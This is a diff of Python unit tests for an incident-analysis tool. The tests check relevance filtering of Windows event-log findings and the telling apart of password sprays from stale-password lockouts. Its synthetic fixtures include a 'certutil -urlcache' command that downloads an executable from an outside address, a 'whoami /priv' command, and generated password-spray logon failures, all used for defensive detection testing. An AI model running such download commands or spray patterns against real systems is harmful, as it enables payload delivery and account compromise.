@@ -76,6 +76,36 @@ class RelevanceTest(Case):
         self.assertIn("carol", parts["accounts"])
         self.assertLessEqual({WEB, "ws-77", DC}, set(parts["hosts"]))
 
+    def test_the_kinds_left_out_are_counted_in_fixed_words(self):
+        """A module's title may name an object of the directory: neither the paragraph nor the digest may carry it."""
+        from voyager.analyzers.incident import relevance
+        title = "Simple LDAP bind for CN=Zelda Quimby,DC=corp,DC=example from 198.51.100.7"
+        res = {"hits": [], "findings": [{"rule": "directory.simple_bind", "module": "directory", "title": title, "hits": [],
+                                         "accounts": [], "addresses": ["198.51.100.7"], "hosts": [], "cat": "directory"}]}
+        relevance.apply(self.ed_of({"seeds": [{"value": "alice"}]}), res, relevance.Selected(["alice"]))
+        self.assertEqual(res["left_out"], {"directory: simple bind": 1})
+        self.assertNotIn("Zelda", relevance.left_out_line(res))
+
+    def ed_of(self, case):
+        tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(tmp.cleanup)
+        ed = Path(tmp.name) / "case" / "entities"
+        ed.mkdir(parents=True)
+        (ed / "case.json").write_text(json.dumps(case), encoding="utf-8")
+        return ed
+
+    def test_a_searched_password_only_others_events_hold_is_not_dropped(self):
+        """It is not told, but it is still in the logs: nothing may take its results away for that."""
+        from voyager import cred_seeds
+        from voyager.analyzers import incident as inc
+        gone = "Old" + PW
+        self.report(["alice", {"value": PW, "slug": "01_cred-1", "kind": "credential"},
+                     {"value": gone, "slug": "02_cred-2", "kind": "credential"}],
+                    [_win_4688(T0, APP, "alice", "0x20", "0x10", "0x98", "cmd.exe /c whoami /priv"), *self.NOISE])
+        inc.ANALYZER.analyze((), self.ed, {"entities_dir": self.ed})
+        self.assertEqual([s["value"] for s, _ in cred_seeds.auto_added(self.ed, prune_stale=True)], [gone])
+        self.assertEqual(cred_seeds.pending(self.ed), [])
+
     def test_an_account_of_another_domain_is_another_account(self):
         def run(t, dom):
             r = _win_4688(t, APP, "alice", hex(t % 9999), "0x10", "0x98", f"cmd.exe /c certutil -urlcache -f http://198.51.100.9/{dom}.exe")
@@ -85,6 +115,20 @@ class RelevanceTest(Case):
         self.assertEqual(sum(s["f"]["count"] for e in ep["all"] for s in [e["obj"]] + e["inside"]
                              if s["f"]["rule"] == "web.cmd"), 1)
         self.assertNotIn("OTHER.exe", md.split("## Scope")[0])
+
+    def test_a_value_is_read_however_its_event_writes_it(self):
+        from voyager.analyzers.incident.relevance import Selected
+        lock = _win_4740(T0, DC, "jdoe", "ws-01")["_raw"].replace(">CORP<", ">WS-01<")
+        logon = _win_4624(T0, APP, "jdoe", "192.0.2.10", "ws-01")["_raw"]
+        for value, text, yes in (
+                ("C:\\Tools\\sync.exe", "ran C:\\Tools\\sync.exe -q", True),
+                ("C:\\Tools\\sync.exe", json.dumps({"image": "C:\\Tools\\sync.exe"}), True),
+                ("C:\\Tools\\sync.exe", "ran C:\\Tools\\sync.exe2", False),
+                ("00:1a:2b:3c:4d:5e", "mac=00:1A:2B:3C:4D:5E", True), ("app-01:8443", "to app-01:8443/x", True),
+                ("app-01:8443", "to app-01:84431", False),
+                ("jdoe@example.com", logon + " upn=jdoe@example.com", True), ("jdoe@example.com", logon, False),
+                ("CORP\\jdoe", lock, True), ("2001:db8::1", "src=2001:0db8:0:0:0:0:0:1", True)):
+            self.assertEqual(Selected([value]).names(text), {value} if yes else set(), (value, text))
 
     def test_a_longer_name_is_another_name(self):
         _, _, ep, _ = self.report(["alice"], [
@@ -169,11 +213,51 @@ class RefusedAccountTest(Case):
         elsewhere = [r for a in ("a1", "a2", "a3") for r in self.refused(2, acct=a, ip="192.0.2.99", ws="ws-9")]
         self.assertEqual(self.lead([*self.refused(), *elsewhere])[0], "refused_account")
 
+    def spray(self, accounts=40, tries=6, ip="203.0.113.9"):
+        """One client's wrong passwords against jdoe and as many other accounts, within five minutes."""
+        names = ["jdoe", *(f"u{i:02d}" for i in range(accounts))]
+        return [_win_4625(T0 + 7200 + (k * len(names) + i) * 300 // (tries * len(names)), APP, a, ip, "ws-66", "0xc000006a")
+                for k in range(tries) for i, a in enumerate(names)]
+
+    def test_a_spray_that_reaches_the_account_is_told_and_not_explained_away(self):
+        known = _win_4624(T0, APP, "jdoe", "192.0.2.10", "ws-01")
+        kind, md = self.lead([known, *self.spray(), _win_4740(T0 + 7600, DC, "jdoe", "ws-66"),
+                              *self.refused(start=T0 + 7700)])
+        self.assertNotEqual(kind, "refused_account")
+        self.assertIn("Password guessing", md)
+        _, md = self.lead([known, *self.spray(tries=1)])
+        self.assertIn("Password guessing", md)
+
+    def test_a_spray_that_never_reaches_the_account_is_counted_as_left_out(self):
+        rows = [r for r in self.spray() if ">jdoe<" not in r["_raw"]]
+        self.lead([_win_4624(T0, APP, "jdoe", "192.0.2.10", "ws-01"), *rows])
+        self.assertEqual(self.res["left_out"], {"Password guessing": 1})
+        self.assertEqual([(f["rule"], f["relevance"]) for f in self.res["all_findings"]], [("auth.guessing", "unrelated")])
+
+    def test_the_tries_that_locked_the_account_do_not_make_its_refusals_guessing(self):
+        """What an outdated saved password looks like: a few wrong tries, the lockout, and refusals from then on."""
+        kind, md = self.lead([_win_4624(T0, APP, "jdoe", "192.0.2.10", "ws-01"),
+                              *self.refused(5, code="0xc000006a", start=T0 + 500), _win_4740(T0 + 600, DC, "jdoe", "ws-01"),
+                              *self.refused()])
+        self.assertEqual(kind, "refused_account")
+        self.assertNotIn("Password guessing", md)
+
+    def test_a_first_logon_after_wrong_passwords_is_not_explained_away(self):
+        known = _win_4624(T0, APP, "jdoe", "192.0.2.10", "ws-01")
+        wrong = self.refused(4, code="0xc000006a", start=T0 + 7200, ip="203.0.113.9", ws="ws-66")
+        for ip in ("203.0.113.9", "203.0.113.8"):       # the client that failed, or another new one
+            kind, _ = self.lead([known, *wrong, _win_4624(T0 + 7300, APP, "jdoe", ip, "ws-66"),
+                                 *self.refused(start=T0 + 7660)])
+            self.assertNotEqual(kind, "refused_account", ip)
+        kind, _ = self.lead([known, *wrong[:1], _win_4624(T0 + 7300, APP, "jdoe", "192.0.2.10", "ws-01"),
+                             *self.refused(start=T0 + 7660)])
+        self.assertEqual(kind, "refused_account")       # its own usual client, after a typing error elsewhere
+
     def test_two_accounts_are_judged_apart(self):
         rows = self.refused() + self.refused(35, code="0xc000006a", start=T0, acct="kate", ip="192.0.2.30", ws="ws-3") \
             + self.refused(acct="kate", ip="192.0.2.30", ws="ws-3")
         kind, md = self.lead(rows, ("jdoe", "kate"))
-        self.assertEqual(kind, "refused_account")
+        self.assertNotEqual(kind, "refused_account")        # kate's guessing is not under a headline about jdoe
         self.assertIn("The account jdoe is locked", md)
         self.assertNotIn("The account kate is locked", md)
 
